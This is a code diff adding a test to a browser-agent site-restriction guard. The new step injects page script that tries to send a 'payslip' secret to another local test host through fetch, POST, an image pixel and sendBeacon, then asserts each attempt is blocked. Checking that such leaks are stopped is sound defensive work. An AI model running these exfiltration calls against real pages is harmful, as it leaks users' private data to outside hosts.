@@ -13,7 +13,7 @@ const MAIL = `http://mail.test:${PORT}/`;
 const OTHER = `http://other.test:${PORT}/`;
 const SETTLE = 1200; // longer than the guard's poll
 
-const { server, posts } = await serve(PORT);
+const { server, posts, hits } = await serve(PORT);
 const botrbac = botrbacHome();
 botrbac.role(["*"]);
 const { guard, agent, close } = await launch({ link: botrbac.link });
@@ -142,6 +142,26 @@ try {
   await role(["*", "site/mail.test"]);
   await A("attach", tab);
   await sleep(SETTLE);
+  await step("only these sites: a page on the list cannot send what it shows to another site", async () => {
+    hits.length = 0;
+    const other = JSON.stringify(OTHER);
+    const tried = await A(
+      "run",
+      tab,
+      `(async () => {
+        const out = [];
+        out.push(await fetch(${other} + "collect?secret=payslip", { mode: "no-cors" }).then(() => "sent", () => "blocked"));
+        out.push(await fetch(${other} + "steal", { method: "POST", mode: "no-cors", body: "x" }).then(() => "sent", () => "blocked"));
+        out.push(await new Promise((ok) => { const i = new Image(); i.onload = () => ok("sent"); i.onerror = () => ok("blocked"); i.src = ${other} + "pixel?secret=payslip"; }));
+        navigator.sendBeacon(${other} + "beacon", "payslip");
+        out.push(await fetch("/").then((r) => (r.ok ? "own site ok" : "own site failed"), () => "own site blocked"));
+        return out.join(", ");
+      })()`,
+    );
+    await sleep(500);
+    assert.equal(tried, "blocked, blocked, blocked, own site ok");
+    assert.deepEqual(hits.filter((h) => h.includes("other.test")), [], "something reached the other site");
+  });
   await step("only these sites: the tab cannot be taken anywhere else", async () => {
     assert.equal(await A("goto", tab, OTHER), "net::ERR_BLOCKED_BY_CLIENT");
   });
